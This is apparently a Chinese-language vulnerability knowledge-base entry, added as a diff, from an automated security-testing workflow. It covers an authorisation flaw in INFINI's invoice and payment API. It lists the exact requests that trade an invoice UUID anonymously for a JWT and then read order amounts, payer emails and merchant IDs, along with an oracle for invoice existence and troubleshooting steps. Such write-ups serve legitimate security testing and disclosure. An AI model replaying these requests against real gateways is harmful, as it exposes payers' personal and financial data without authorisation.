@@ -1,0 +1,93 @@
+# INFINI 发票 /pay 匿名换 JWT → acquiring/order 越权读金额与付款人 PII
+
+## 0. 一句话
+
+`GET /invoice/api/v1/invoices/{uuid}/pay` 不做会话/归属校验，匿名返回 `order_id` + payment-service 的 HS256 JWT；把该 JWT 拿去 `GET /v1/public/acquiring/order?order_id=` 就得到该订单的金额、币种、付款人邮箱、商户 uid。**发票 UUID 本身就是凭据**，一旦从邮件 / checkout 链接 / 分享地址泄露，任何人对 open 发票可永久读取这些财务与 PII 数据。
+
+同族但不同端点（payment/list、payment/quote、payment_id=NUL schema）见 KB 条目 `infini-openapi-v1-acquiring-payment-checkout-jwt-nul-schema`（#514）；本条补的是 `/acquiring/order` 的**跨租户金额 + 付款人 PII 读取**与 /pay 的三态 oracle。
+
+---
+
+## 1. 前置条件
+
+- 任一 **open 状态**的发票 UUID（付款邮件正文/链接、商户侧分享的 checkout 地址、前端请求记录、日志泄露等）
+- 无需 Cookie / Authorization / API Key / 商户密钥
+- 能直连 gateway 宿主（dev 与生产接口同构，仅域名不同）
+
+---
+
+## 2. 第一步：匿名换 order_id 与 JWT
+
+```http
+GET /invoice/api/v1/invoices/<INVOICE_UUID>/pay HTTP/1.1
+Host: gateway-dev.infini-labs.xyz
+```
+
+```json
+HTTP/1.1 200
+{"code":0,"data":{
+  "order_id":"<ORDER_ID>",
+  "checkout_url":"https://pay-dev.../payment?order_id=<ORDER_ID>&token=eyJhbGciOiJIUzI1NiIs..."
+}}
+```
+
+- 不带任何 Cookie/Authorization 也返回 200
+- `token` 是 HS256 JWT，只绑定该 order，可当 payment-service 的 Bearer 用
+- 把 `checkout_url` 里的 `token=` 原样取出即可，不必解析
+
+## 3. 第二步：用该 JWT 读订单财务数据与付款人 PII
+
+```http
+GET /v1/public/acquiring/order?order_id=<ORDER_ID> HTTP/1.1
+Host: gateway-dev.infini-labs.xyz
+Authorization: Bearer <上一步的 JWT>
+```
+
+```json
+HTTP/1.1 200
+{"code":0,"data":{
+  "order_amount":"1",
+  "order_currency":"USD",
+  "email":"<付款人邮箱>",
+  "merchant_id":"<MERCHANT_UUID>",
+  "merchant_info":{"uid":"<MERCHANT_UID>"}
+}}
+```
+
+价值：金额 + 币种（资金数据）、付款人邮箱（PII）、商户 id/uid（可作横向测绘锚点）。身份仅来自发票 UUID，服务端不回验调用者是否为该发票的付款方/商户。
+
+## 4. 判据
+
+| 请求 | 期望 | 说明 |
+|---|---|---|
+| `GET /invoices/<open_uuid>/pay`（无凭据） | 200 + code 0 + order_id/checkout_url | 成立 |
+| `GET /v1/public/acquiring/order?order_id=<ORDER_ID>` + Bearer JWT | 200 + code 0 + order_amount/order_currency/email/merchant_info | 成立，跨租户读 |
+| `GET /invoices/<drafting_uuid>/pay` | `{"code":91105}` | 发票存在但状态非 open |
+| `GET /invoices/<random_uuid>/pay` | `{"code":91106}` | 发票不存在 |
+| `GET /invoices/<uuid>`（不带 /pay，无凭据） | `{"code":401}` | 对照：普通详情接口是有鉴权的，只有 /pay 免认证 |
+
+- oracle 判定：91105/91106 是稳定业务码，可用来确认发票是否存在及状态；不要写死成 HTTP 200 就认为成功，要区分 code。
+- order 接口若无数据/参数错，返回码会变化；以 `data.order_amount` 等字段出现为成功判据。
+
+## 5. 失败排查
+
+| 现象 | 原因 |
+|---|---|
+| /pay 返回 401 | 打的不是 /pay 子路径，或该部署已给 /pay 加了会话校验（修复后） |
+| /pay 返回 91105 | 发票状态是 drafting/已关闭，换 open 状态的发票 |
+| /pay 返回 91106 | UUID 不存在/写错 |
+| order 接口 401/403 | JWT 过期、被截断，或该环境不认此 token（dev JWT 不被生产接受） |
+| order 返回 code 0 但 data 为空 | 该 order 在对应环境不存在（dev/prod 订单表隔离） |
+
+## 6. 边界与定级
+
+- 只能读**该发票对应订单**的数据，不能凭一个 JWT 枚举他人 order_id（服务端按 token 绑定 order/merchant），所以是「凭据泄露即可读」而非批量枚举。
+- 泄漏面取决于发票 UUID 的外泄途径（邮件转发、checkout 链接被日志/Referer 记录、商户分享），一旦泄露即长期有效。
+- dev 环境复现了生产同型缺陷（生产侧对应另一条 finding）；dev JWT 不被生产接受，dev 数据本身价值有限，故本条定 medium。
+- 若要把面扩到支付记录/费率，见 #514（payment/list、payment/quote）。
+
+## 7. 复现记录
+
+- 发现：finding#143（task#2 infini.money），finding_checks=verified
+- 实测：2026-11-03 13:4x UTC，ARTEX 执行机 python requests 直连 gateway-dev
+- 原始报文：`/opt/artex/data/tasks/2/iDEVINV4/{pay_anon.json,order_anon.json,inv_create_final.json}`
